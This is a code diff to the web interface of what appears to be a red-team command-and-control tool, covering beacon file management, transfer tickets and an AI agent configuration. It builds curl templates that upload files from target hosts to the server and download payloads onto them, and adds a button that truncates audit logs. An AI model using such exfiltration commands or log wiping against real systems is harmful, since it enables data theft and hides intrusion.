B`}\n修改时间：${entry.mtime || '—'}`}>{entry.name}</span><span className="file-size">{entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}</span><span className="file-time">{entry.mtime?.slice(5, 16) || '—'}</span></button>)}{!treeRows.length && <div className="empty">目录为空或尚未加载</div>}</div>
         {fileMsg && <div className="hint">{fileMsg}</div>}
       </Panel>
       <Panel title={selectedFile ? selectedFile.path : '文件查看 / 编辑'} eyebrow="FILE EDITOR" className="file-editor-panel" right={selectedFile ? <div className="quick-buttons"><button className={fileMode === 'view' ? 'primary' : 'ghost'} onClick={() => setFileMode('view')}>查看</button><button className={fileMode === 'edit' ? 'primary' : 'ghost'} onClick={() => setFileMode('edit')} disabled={selectedFile.binary}>编辑</button><button className="ghost" onClick={downloadSelected} disabled={!selectedFile.path || busy}>下载</button></div> : null}>
         {selectedFile ? <>
-          <div className="file-meta"><span>{selectedFile.binary ? 'BINARY' : 'TEXT'}</span><span>{selectedFile.text?.length || 0} chars</span>{fileMode === 'edit' && <span className="warn">编辑模式</span>}</div>
+          <div className="file-meta"><span title={selectedFile.path}>路径：{selectedFile.path}</span><span>{selectedFile.binary ? 'BINARY' : 'TEXT'}</span><span>{selectedFile.text?.length || 0} chars</span>{fileMode === 'edit' && <span className="warn">编辑模式</span>}</div>
           {fileMode === 'edit' ? <textarea className="file-editor" value={fileEdit} onChange={e => setFileEdit(e.target.value)} spellCheck={false} /> : <pre className="file-viewer">{selectedFile.binary ? `[binary]\n${(selectedFile.content_b64 || '').slice(0, 4000)}` : selectedFile.text}</pre>}
           {fileMode === 'edit' && <div className="modal-actions"><button className="ghost" onClick={() => { setFileEdit(selectedFile.text); setFileMode('view') }}>取消</button><button className="primary" onClick={saveSelectedFile} disabled={busy}>保存到目标</button></div>}
         </> : <div className="empty">在左侧选择文件查看或编辑。</div>}
@@ -2250,12 +2305,12 @@ function AIGuide() {
   const cancelEdit = () => { setDraft(template); setEditing(false) }
   const resetTemplate = () => { setDraft(AI_GUIDE_TEXT); setTemplate(AI_GUIDE_TEXT); localStorage.removeItem('pyexec_ai_guide_template'); setSaveMsg('已恢复默认教程') }
   return <div className="page ai-guide-page">
-    <header className="page-head"><div><div className="eyebrow">AI INTEGRATION MANUAL</div><h1>AI 教程<span>_</span></h1><p>自动填入当前服务端地址、端口和三类 Token；编辑时显示可替换占位符，保存后自动替换成真实值。</p>{loadMsg && <span className="hint">动态上下文加载失败：{loadMsg}</span>}{saveMsg && <span className="hint">{saveMsg}</span>}</div>
+    <header className="page-head"><div><div className="eyebrow">AI INTEGRATION MANUAL</div><h1>AI 教程<span>_</span></h1><p>自动填入当前服务端地址和端口；Token 不会由接口返回，请在下方手动填写。</p>{loadMsg && <span className="hint">动态上下文加载失败：{loadMsg}</span>}{saveMsg && <span className="hint">{saveMsg}</span>}</div>
       <div className="ai-guide-actions">{editing ? <><button className="ghost" onClick={resetTemplate}>恢复默认</button><button className="ghost" onClick={cancelEdit}>取消</button><button className="primary" onClick={saveEdit}>保存教程</button></> : <><button className="ghost" onClick={() => setMarkdownMode(prev => !prev)}>{markdownMode ? '显示原文' : 'Markdown 渲染'}</button><button className="ghost" onClick={startEdit}>编辑教程</button><CopyButton text={text}>复制 AI 教程</CopyButton></>}</div>
     </header>
     <Panel title="动态上下文" eyebrow="AUTO FILL / MANUAL OVERRIDE" right={<button className="ghost" onClick={clearGuideOverrides}>清空手填值</button>}>
       <div className="ai-guide-context-panel">
-        <div className="ai-guide-context-hint">客户端能获取的字段会自动填入；获取不到的值请在这里手填。修改后教程会实时重新渲染，并保存到本机浏览器。</div>
+        <div className="ai-guide-context-hint">服务端地址和端口会自动填入；三类 Token 出于安全原因不会自动返回，请在此手动填写。修改会保存到本机浏览器。</div>
         <div className="ai-guide-context-grid">
           {AI_GUIDE_CONTEXT_FIELDS.map(([key, label, placeholder]) => <label key={key}><span>{label}</span><input value={guideValue(key)} onChange={e => updateGuideContext(key, e.target.value)} placeholder={placeholder} autoComplete="off" spellCheck={false} /></label>)}
         </div>
@@ -2331,7 +2386,7 @@ function AIAgent({ onOpenApprovals }) {
       // never send the user back to the API-key setup screen.
       const c = await localJson('/api/ai-agent/config')
       setConfig(c)
-      setBaseUrl(c.base_url || 'https://api.deepseek.com'); setModel(c.model || 'deepseek-flash'); setThinking(c.thinking || 'max'); setCompatMode(c.compat_mode === 'claude' ? 'claude' : 'openai'); setApprovalMode(['human','ai','none'].includes(c.approval_mode) ? c.approval_mode : 'ai'); setRolePrompt(c.role_prompt || '')
+      setBaseUrl(c.base_url || 'https://api.deepseek.com'); setModel(c.model || 'deepseek-flash'); setThinking(c.thinking || 'max'); setCompatMode(c.compat_mode === 'claude' ? 'claude' : 'openai'); setApprovalMode(['human','ai'].includes(c.approval_mode) ? c.approval_mode : 'ai'); setRolePrompt(c.role_prompt || '')
       try { const m = await localJson('/api/ai-agent/memory'); setMemory(m.items || []) } catch { setMemory([]) }
       try { const n = await localJson('/api/notebooks'); setSkillNotes((n.items || []).filter(item => item.category === 'redteam')) } catch { setSkillNotes([]) }
     } catch (err) { setError(err.message); setConfig(null) } finally { setLoading(false) }
@@ -2626,7 +2681,7 @@ function AIAgent({ onOpenApprovals }) {
         </div>
         <div className="agent-form">
           <label>思考强度<select value={thinking} onChange={e => setThinking(e.target.value)}><option value="min">Min</option><option value="low">Low</option><option value="medium">Medium</option><option value="high">High</option><option value="max">Max（默认）</option></select></label>
-          <label>工具审批模式<select value={approvalMode} onChange={e => setApprovalMode(e.target.value)}><option value="human">人工审批（每次工具都确认）</option><option value="ai">AI 审批</option><option value="none">无审批</option></select></label>
+          <label>工具审批模式<select value={approvalMode} onChange={e => setApprovalMode(e.target.value)}><option value="human">人工审批（每次工具都确认）</option><option value="ai">AI Approver 自动审批</option></select></label>
           <label>角色提示词<textarea value={rolePrompt} onChange={e => setRolePrompt(e.target.value)} /></label>
           <div className="hint">系统只支持两种 API 发送格式：OpenAI Chat Completions 和 Anthropic Claude Messages。模型列表和连接测试都会按所选格式调用。</div>
           <button className="primary" onClick={saveConfig}>保存并进入 AI 模式</button>
@@ -2665,7 +2720,7 @@ function AIAgent({ onOpenApprovals }) {
         <label>模型<div className="agent-inline-input"><input list="ai-model-options" value={model} onChange={e => setModel(e.target.value)} /><button className="ghost" onClick={fetchModels} disabled={modelBusy}>{modelBusy ? '…' : '获取'}</button></div><datalist id="ai-model-options">{models.map(item => <option key={item} value={item} />)}</datalist></label>
         <label>思考强度<select value={thinking} onChange={e => setThinking(e.target.value)}><option value="min">Min</option><option value="low">Low</option><option value="medium">Medium</option><option value="high">High</option><option value="max">Max（默认）</option></select></label>
         <label>API 发送格式<select value={compatMode} onChange={e => setCompatMode(e.target.value)}><option value="openai">OpenAI</option><option value="claude">Anthropic</option></select></label>
-        <label>工具审批模式<select value={approvalMode} onChange={e => setApprovalMode(e.target.value)}><option value="human">人工审批（每次工具都确认）</option><option value="ai">AI 审批</option><option value="none">无审批</option></select></label>
+        <label>工具审批模式<select value={approvalMode} onChange={e => setApprovalMode(e.target.value)}><option value="human">人工审批（每次工具都确认）</option><option value="ai">AI Approver 自动审批</option></select></label>
         <div className="hint">服务端“逐条审批”开启时，AI Agent 的写操作会以 AI Worker 身份进入审批页面；AI 不能审批自己的操作。</div>
         <label>角色提示词<textarea value={rolePrompt} onChange={e => setRolePrompt(e.target.value)} /></label>
         <div className="agent-skill-config"><div className="agent-skill-head"><strong>Skills</strong><span className="micro">红队笔记注入</span></div>{skillNotes.map(note => <label className="agent-skill-row" key={note.id}><input type="checkbox" checked={Boolean(note.ai_skill)} onChange={() => toggleSkill(note)} /><span>{note.title || '未命名红队笔记'}</span><small>{note.ai_skill ? '已启用' : '未启用'}</small></label>)}{!skillNotes.length && <div className="hint">还没有红队笔记。可在记事本页面创建后在这里启用。</div>}</div>
@@ -2773,6 +2828,7 @@ function Notebooks() {
 }
 
 function FileManagerPage({ beacons }) {
+  const [confirm, confirmModal] = useConfirm()
   const [files, setFiles] = useState([])
   const [tickets, setTickets] = useState([])
   const [settings, setSettings] = useState({ ip_allowlist: ['0.0.0.0/0'], allow_browser_upload: true, payload_download_ip_restricted: true })
@@ -2790,7 +2846,7 @@ function FileManagerPage({ beacons }) {
   const [ticketIpDraft, setTicketIpDraft] = useState('')
   const [ticketImportOpen, setTicketImportOpen] = useState(false)
   const [ticketImportText, setTicketImportText] = useState('')
-  const emptyTicketForm = { direction: 'upload', artifact_id: '', folder: '', filename: '', max_bytes: 2147483648, max_uses: 1, unlimited_uses: false, ttl_seconds: 3600, unlimited_ttl: false, allowed_ips: [] }
+  const emptyTicketForm = { direction: 'upload', max_bytes: 2147483648, max_uses: 1, unlimited_uses: false, ttl_seconds: 3600, unlimited_ttl: false, allowed_ips: [] }
   const [ticketForm, setTicketForm] = useState(emptyTicketForm)
   const auth = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
   const onlineBeacons = beacons.filter(item => item.status === 'online')
@@ -2806,10 +2862,30 @@ function FileManagerPage({ beacons }) {
     if (!file) return
     setBusy(true); setMsg(`上传 ${file.name} …`)
     try {
-      const response = await fetch('/api/file-manager/upload', { method: 'POST', headers: { ...auth(), 'X-File-Name': encodeURIComponent(file.name) }, body: file })
-      if (!response.ok) throw new Error(`上传失败：HTTP ${response.status}`)
-      const data = await response.json()
-      setMsg(`已上传到服务端：${data.name || file.name} · ${data.size || file.size} B`)
+      const chunkSize = 32 * 1024 * 1024
+      if (file.size > 64 * 1024 * 1024) {
+        const uploadId = (globalThis.crypto?.randomUUID?.() || `${Date.now()}_${Math.random().toString(16).slice(2)}`).replace(/-/g, '')
+        const total = Math.ceil(file.size / chunkSize)
+        let fileSha256 = ''
+        if (globalThis.crypto?.subtle) {
+          const digest = await globalThis.crypto.subtle.digest('SHA-256', await file.arrayBuffer())
+          fileSha256 = Array.from(new Uint8Array(digest)).map(byte => byte.toString(16).padStart(2, '0')).join('')
+        }
+        for (let index = 0; index < total; index += 1) {
+          const chunk = file.slice(index * chunkSize, Math.min(file.size, (index + 1) * chunkSize))
+          const response = await fetch('/api/file-manager/upload-chunk', {
+            method: 'POST',
+            headers: { ...auth(), 'X-Upload-Id': uploadId, 'X-Chunk-Index': String(index), 'X-Chunk-Total': String(total), 'X-File-Name': encodeURIComponent(file.name), ...(fileSha256 ? { 'X-File-SHA256': fileSha256 } : {}) },
+            body: chunk,
+          })
+          if (!response.ok) throw new Error(`分片上传失败：HTTP ${response.status}（${index + 1}/${total}）`)
+          setMsg(`分片上传 ${index + 1}/${total} · ${file.name}`)
+        }
+      } else {
+        const response = await fetch('/api/file-manager/upload', { method: 'POST', headers: { ...auth(), 'X-File-Name': encodeURIComponent(file.name) }, body: file })
+        if (!response.ok) throw new Error(`上传失败：HTTP ${response.status}`)
+      }
+      setMsg(`已上传到服务端：${file.name} · ${file.size} B`)
       await load()
     } catch (err) { setMsg(err.message) } finally { setBusy(false) }
   }
@@ -2827,7 +2903,7 @@ function FileManagerPage({ beacons }) {
     } catch (err) { setMsg(err.message) } finally { setBusy(false) }
   }
   const deleteFile = async (artifact) => {
-    if (!window.confirm(`删除 ${artifact.name}？`)) return
+    if (!(await confirm(`删除 ${artifact.name}？`))) return
     setBusy(true); setMsg('')
     try { await action('file.artifact.delete', { artifact_id: artifact.artifact_id }); setMsg(`已删除 ${artifact.name}`); await load() }
     catch (err) { setMsg(err.message) } finally { setBusy(false) }
@@ -2863,7 +2939,7 @@ function FileManagerPage({ beacons }) {
   }
   const openEditTicket = (ticket) => {
     setTicketForm({
-      direction: ticket.direction, artifact_id: '', folder: ticket.folder || '', filename: ticket.filename || '',
+      direction: ticket.direction,
       max_bytes: ticket.max_bytes || 2147483648,
       max_uses: Number(ticket.max_uses ?? 1) || 1,
       unlimited_uses: Number(ticket.max_uses ?? 1) === 0,
@@ -2891,7 +2967,7 @@ function FileManagerPage({ beacons }) {
     if (!ticketForm.allowed_ips.length) { setMsg('请至少为这个 Ticket 添加一个允许来源 IP'); return }
     setBusy(true); setMsg('')
     try {
-      const payload = { direction: ticketForm.direction, artifact_id: ticketForm.artifact_id, folder: ticketForm.folder, filename: ticketForm.filename, max_bytes: Number(ticketForm.max_bytes), max_uses: ticketForm.unlimited_uses ? 0 : Number(ticketForm.max_uses || 1), ttl_seconds: ticketForm.unlimited_ttl ? 0 : Number(ticketForm.ttl_seconds || 0), allowed_ips: ticketForm.allowed_ips }
+      const payload = { direction: ticketForm.direction, max_bytes: Number(ticketForm.max_bytes), max_uses: ticketForm.unlimited_uses ? 0 : Number(ticketForm.max_uses || 1), ttl_seconds: ticketForm.unlimited_ttl ? 0 : Number(ticketForm.ttl_seconds || 0), allowed_ips: ticketForm.allowed_ips }
       if (ticketModal?.mode === 'edit') {
         await action('file.ticket.update', { ticket_id: ticketModal.ticket_id, ...payload })
         setMsg('Ticket 已更新')
@@ -2903,12 +2979,12 @@ function FileManagerPage({ beacons }) {
     } catch (err) { setMsg(err.message) } finally { setBusy(false) }
   }
   const deleteTicket = async (ticket) => {
-    if (!window.confirm(`删除 Ticket ${ticket.id}？`)) return
+    if (!(await confirm(`删除 Ticket ${ticket.id}？`))) return
     try { await action('file.ticket.delete', { ticket_id: ticket.id }); setMsg(`Ticket 已删除：${ticket.id}`); await load() }
     catch (err) { setMsg(err.message) }
   }
   const deleteInvalidTickets = async () => {
-    if (!window.confirm('移除所有失效传输路径？')) return
+    if (!(await confirm('移除所有失效传输路径？'))) return
     setBusy(true); setMsg('')
     try {
       const result = await action('file.ticket.delete_invalid', {})
@@ -2918,8 +2994,8 @@ function FileManagerPage({ beacons }) {
   }
   const ticketCurl = (ticket) => {
     const base = ticket.url || `${window.location.protocol}//${window.location.hostname}:61325${ticket.url_path || ''}`
-    if (ticket.direction === 'upload') return `curl -fS -X PUT -H "X-File-Name: <原文件名>" --data-binary @<本地文件> "${base}"`
-    return `curl -fL -o "<保存文件名>" "${base}<随机文件夹>/<原文件名>.file"`
+    if (ticket.direction === 'upload') return `curl -fS -X PUT -H "X-File-Name: <原文件名>" --data-binary @<本地文件> ${shellQuote(base)}`
+    return `curl -fL -o "<保存文件名>" ${shellQuote(`${base}<随机文件夹>/<原文件名>.file`)}`
   }
   const copyTicketCurl = async (ticket) => {
     try { await navigator.clipboard.writeText(ticketCurl(ticket)); setMsg('curl 命令已复制') }
@@ -2939,6 +3015,24 @@ function FileManagerPage({ beacons }) {
       await load()
     } catch (err) { setMsg(err.message) } finally { setBusy(false) }
   }
+  const cleanupRuntime = async () => {
+    if (!(await confirm('清理过期事件、过期 payload、旧 onboarding 下载，并截断服务端日志？'))) return
+    setBusy(true); setMsg('')
+    try {
+      const result = await action('maintenance.cleanup', { keep_days: 7 })
+      setMsg(`清理完成：事件 ${result.events_removed || 0}，payload ${result.payloads_removed || 0}，下载 ${result.downloads_removed || 0}，reservation ${result.reservations_removed || 0}`)
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+
+  const cleanupLogs = async () => {
+    if (!(await confirm('单独清理 logs/*.log 审计日志？该操作不可恢复。'))) return
+    setBusy(true); setMsg('')
+    try {
+      const result = await action('maintenance.logs.cleanup', { confirm: true })
+      setMsg(`日志清理完成：${result.logs_truncated || 0} 个文件`)
+    } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+
   const saveSettings = async () => {
     setBusy(true); setMsg('')
     try {
@@ -2976,8 +3070,8 @@ function FileManagerPage({ beacons }) {
     if (n >= 1024) return `${(n / 1024).toFixed(1)} KB`
     return `${n} B`
   }
-  return <div className="page file-manager-page">
-    <header className="page-head"><div><div className="eyebrow">ARTIFACT VAULT / 61325 TRANSFER PLANE</div><h1>文件管理<span>_</span></h1><p>管理从目标收集的文件、下发到目标的服务端文件，以及 61325 随机传输路径和来源 IP 白名单。</p></div><div className="quick-buttons"><label className="ghost file-upload-label">{busy ? '处理中…' : '上传文件到服务端'}<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadBrowser(file) }} disabled={busy} /></label><button className="ghost" onClick={load}>刷新</button></div></header>
+  return <><div className="page file-manager-page">
+    <header className="page-head"><div><div className="eyebrow">ARTIFACT VAULT / 61325 TRANSFER PLANE</div><h1>文件管理<span>_</span></h1><p>管理从目标收集的文件、下发到目标的服务端文件，以及 61325 随机传输路径和来源 IP 白名单。</p></div><div className="quick-buttons"><label className="ghost file-upload-label">{busy ? '处理中…' : '上传文件到服务端'}<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadBrowser(file) }} disabled={busy} /></label><button className="ghost" onClick={cleanupRuntime} disabled={busy}>清理运行数据</button><button className="ghost danger" onClick={cleanupLogs} disabled={busy}>单独清理日志</button><button className="ghost" onClick={load}>刷新</button></div></header>
     {msg && <Banner text={msg} />}
     <Panel title="服务端文件" eyebrow="SERVER ARTIFACTS" right={<span className="micro">{files.length} FILES · MAX 10 VISIBLE</span>}>
       <div className="file-table-scroll">
@@ -3028,7 +3122,7 @@ function FileManagerPage({ beacons }) {
     {importOpen && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">BATCH IMPORT</div><h2>批量导入 IP 白名单</h2><p className="micro">每行一个 CIDR / IP，也支持逗号分隔。</p></div><button className="ghost" onClick={() => setImportOpen(false)}>关闭</button></div><div className="form"><textarea className="import-ip-textarea" value={importText} onChange={e => setImportText(e.target.value)} placeholder="192.0.2.0/24&#10;10.0.0.5/32" autoFocus /><div className="modal-actions"><button className="ghost" onClick={() => setImportOpen(false)}>取消</button><button className="primary" onClick={importIps}>导入</button></div></div></div></div>}
     {ticketModal && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">RANDOM TRANSFER TICKET</div><h2>{ticketModal.mode === 'edit' ? '编辑 Ticket' : '新增 Ticket'}</h2><p className="micro">每个 Ticket 独立设置来源 IP 白名单、有效期和最大大小。</p></div><button className="ghost" onClick={() => setTicketModal(null)}>关闭</button></div><div className="form"><label>传输方向<select value={ticketForm.direction} disabled={ticketModal.mode === 'edit'} onChange={e => setTicketForm({ ...ticketForm, direction: e.target.value })}><option value="upload">上传（目标 → 服务端）</option><option value="download">下载（服务端 → 目标 / 浏览器）</option></select></label>{ticketForm.direction === 'download' ? <div className="hint">下载 Ticket 不绑定文件。创建后把服务端文件中的 /随机文件夹/原文件名.file 追加到下载 URL 后面即可形成完整 curl 下载命令。</div> : <div className="hint">上传 Ticket 只需要 URL：/u/&lt;ticket&gt;/。上传时服务端自动生成随机文件夹和原文件名 + .file。</div>}<div className="file-security-section"><div className="file-security-head"><div><strong>允许来源 IP 白名单</strong><small>这个 Ticket 独立校验，不会自动继承其他 Ticket 的修改</small></div></div><div className="ip-pill-list">{ticketForm.allowed_ips.length ? ticketForm.allowed_ips.map(value => <span className="ip-pill" key={value}><code>{value}</code><button onClick={() => removeTicketIp(value)}>×</button></span>) : <span className="empty">尚未添加允许 IP；未设置时 Ticket 无法通过 IP 校验。</span>}</div><div className="ip-add-row"><input value={ticketIpDraft} onChange={e => setTicketIpDraft(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); addTicketIp() } }} placeholder="CIDR / IP" /><button className="primary" onClick={addTicketIp}>添加 IP</button><button className="ghost" onClick={() => setTicketImportOpen(prev => !prev)}>批量导入</button></div>{ticketImportOpen && <div className="ticket-import-box"><textarea className="import-ip-textarea" value={ticketImportText} onChange={e => setTicketImportText(e.target.value)} placeholder="每行一个 CIDR / IP，也支持逗号分隔&#10;192.0.2.0/24&#10;10.0.0.5/32" autoFocus /><button className="primary" onClick={importTicketIps}>导入到当前 Ticket</button></div>}</div><div className="ticket-limit-block"><label>最大文件大小(bytes)<input type="number" min="1" value={ticketForm.max_bytes} onChange={e => setTicketForm({ ...ticketForm, max_bytes: e.target.value })} /></label><div className="ticket-limit-row"><label>失效次数（一次上传/下载算一次）<input type="number" min="1" value={ticketForm.max_uses} disabled={ticketForm.unlimited_uses} onChange={e => setTicketForm({ ...ticketForm, max_uses: e.target.value })} /></label><label>有效期(秒)<input type="number" min="30" value={ticketForm.ttl_seconds} disabled={ticketForm.unlimited_ttl} onChange={e => setTicketForm({ ...ticketForm, ttl_seconds: e.target.value })} /></label><label className="checkbox-line"><input type="checkbox" checked={ticketForm.unlimited_uses} onChange={e => setTicketForm({ ...ticketForm, unlimited_uses: e.target.checked })} /> 无限次数</label><label className="checkbox-line"><input type="checkbox" checked={ticketForm.unlimited_ttl} onChange={e => setTicketForm({ ...ticketForm, unlimited_ttl: e.target.checked })} /> 无限有效期</label></div></div><div className="modal-actions"><button className="ghost" onClick={() => setTicketModal(null)}>取消</button><button className="primary" onClick={saveTicket} disabled={busy}>{ticketModal.mode === 'edit' ? '保存 Ticket' : '创建 Ticket'}</button></div></div></div></div>}
     {pushArtifact && <div className="modal-back"><div className="modal"><div className="modal-head"><div><div className="eyebrow">PUSH ARTIFACT</div><h2>下发到 Beacon</h2><p className="micro">{pushArtifact.name} · {fmtBytes(pushArtifact.size)}</p></div><button className="ghost" onClick={() => setPushArtifact(null)}>关闭</button></div><div className="form"><label>目标 Beacon<select value={pushBeacon} onChange={e => setPushBeacon(e.target.value)}>{onlineBeacons.map(item => <option value={item.id} key={item.id}>{item.hostname} · {item.remote_ip || item.client_ip || '—'} · {item.protocol} · Beacon ID: {item.id}</option>)}</select></label>{pushBeacon && <div className="hint">对应 Beacon ID：<code>{pushBeacon}</code></div>}<label>目标路径<input value={pushPath} onChange={e => setPushPath(e.target.value)} /></label>{!onlineBeacons.length && <div className="empty">当前没有在线 Beacon</div>}<div className="modal-actions"><button className="ghost" onClick={() => setPushArtifact(null)}>取消</button><button className="primary" onClick={pushToBeacon} disabled={busy || !onlineBeacons.length}>下发文件</button></div></div></div></div>}
-  </div>
+  </div>{confirmModal}</>
 }
 
 function Approvals({ approvals, status, refresh }) {
